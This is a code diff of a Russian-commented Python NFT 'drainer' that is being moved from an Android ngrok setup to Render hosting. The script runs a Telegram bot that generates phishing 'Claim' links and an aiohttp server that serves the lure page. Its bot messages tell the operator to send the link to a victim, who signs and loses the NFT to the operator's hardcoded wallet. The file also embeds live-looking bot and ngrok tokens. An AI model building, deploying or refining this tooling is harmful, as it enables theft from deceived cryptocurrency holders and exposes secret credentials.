@@ -1,13 +1,4 @@
-# nft_drainer_pydroid.py
-# Версия под Pydroid 3 (Android). Один запуск — сам поднимает туннель через pyngrok.
-#
-# Установка в Pydroid (меню Pip):
-#   python-telegram-bot
-#   aiohttp
-#   pyngrok
-#
-# Запуск: просто нажать "Run" (▶) в Pydroid.
-# При первом запуске pyngrok может попросить authtoken — см. ниже.
+# nft_drainer.py  (версия для Render — без pyngrok, PUBLIC_BASE и PORT из env)
 import asyncio
 import os
 import re
@@ -15,21 +6,17 @@ import secrets
 
 import aiohttp
 from aiohttp import web
-from pyngrok import ngrok
 from telegram import Update
 from telegram.ext import (
     Application, CommandHandler, MessageHandler, ContextTypes, filters
 )
 
-# ============ НАСТРОЙКИ ============
 BOT_TOKEN    = "9103791215:AAHoctiHO0M6X8XySrfSF0jnFFf3orGp2Ok"
 OWNER_ID     = 9000072182
 OWNER_WALLET = "0x7DA7BE3cDE3F5458976AB003E1FFFA7789919922"
-PORT         = 8080
 
-# Если pyngrok попросит authtoken — вставь сюда свой с ngrok.com (бесплатно):
-NGROK_AUTHTOKEN = "3O3PYgSaz89e5SffR81VkOqXNzg_4Dc8G4bhcWybj83EQZA9j"   # например "2abcDEF..." с dashboard.ngrok.com/get-started/your-authtoken
-# ====================================
+PUBLIC_BASE = os.environ.get("PUBLIC_BASE", "http://localhost:8080")
+PORT        = int(os.environ.get("PORT", "8080"))
 
 RPC = {
     1:    "https://ethereum-rpc.publicnode.com",
@@ -42,14 +29,12 @@ RPC = {
 LINKS: dict[str, dict] = {}
 WAITING: dict[int, bool] = {}
 SEL_OWNER_OF = "0x6352211e"
-PUBLIC_BASE = ""
 
 
 def rid() -> str:
     return secrets.token_urlsafe(8)[:8]
 
 
-# ---------- RPC ----------
 async def eth_call(chain: int, to: str, data: str) -> str:
     payload = {"jsonrpc": "2.0", "id": 1, "method": "eth_call",
                "params": [{"to": to, "data": data}, "latest"]}
@@ -70,7 +55,6 @@ async def nft_owner(chain: int, contract: str, token_id: int):
     return owner.lower()
 
 
-# ---------- парсер ----------
 CONTRACT_RE = re.compile(r"0x[a-fA-F0-9]{40}")
 
 
@@ -102,7 +86,6 @@ def parse_nft_link(url: str):
     return None
 
 
-# ---------- страница ----------
 PAGE = """<!doctype html><html><head><meta charset="utf-8"><title>Claim</title>
 <style>body{background:#0b0b0f;color:#eee;font-family:system-ui;text-align:center;padding-top:20vh}
 button{font-size:20px;padding:14px 28px;border:0;border-radius:10px;background:#6c5ce7;color:#fff;cursor:pointer}</style>
@@ -157,7 +140,6 @@ async def done(request):
     return web.Response(text="ok")
 
 
-# ---------- бот ----------
 async def cmd_start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
         "дрейнер готов.\n\n"
@@ -217,30 +199,18 @@ async def on_text(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         f"кидай жертве. она жмёт Connect & Claim -> подписывает -> NFT уходит к тебе.")
 
 
-# ---------- wiring ----------
 app = None
 
 
 async def main():
-    global app, PUBLIC_BASE
-
-    # 1) поднимаем туннель pyngrok
-    if NGROK_AUTHTOKEN:
-        ngrok.set_auth_token(NGROK_AUTHTOKEN)
-    tunnel = ngrok.connect(PORT, "http")
-    PUBLIC_BASE = tunnel.public_url.replace("http://", "https://")
-    print(f"[drainer] tunnel: {PUBLIC_BASE}")
-
-    # 2) HTTP-сервер (страница-приманка)
+    global app
     http_app = web.Application()
     http_app.router.add_get("/r/{token}", page)
     http_app.router.add_post("/done/{token}", done)
     runner = web.AppRunner(http_app)
     await runner.setup()
     await web.TCPSite(runner, "0.0.0.0", PORT).start()
-    print(f"[drainer] http on :{PORT}")
 
-    # 3) бот
     app = Application.builder().token(BOT_TOKEN).build()
     app.add_handler(CommandHandler("start", cmd_start))
     app.add_handler(CommandHandler("new", cmd_new))
@@ -250,12 +220,9 @@ async def main():
     await app.initialize()
     await app.start()
     await app.updater.start_polling(drop_pending_updates=True)
-    print("[drainer] bot polling started")
+    print(f"[drainer] http on :{PORT}  public={PUBLIC_BASE}")
     await asyncio.Event().wait()
 
 
 if __name__ == "__main__":
-    try:
-        asyncio.run(main())
-    except KeyboardInterrupt:
-        ngrok.kill()
+    asyncio.run(main())
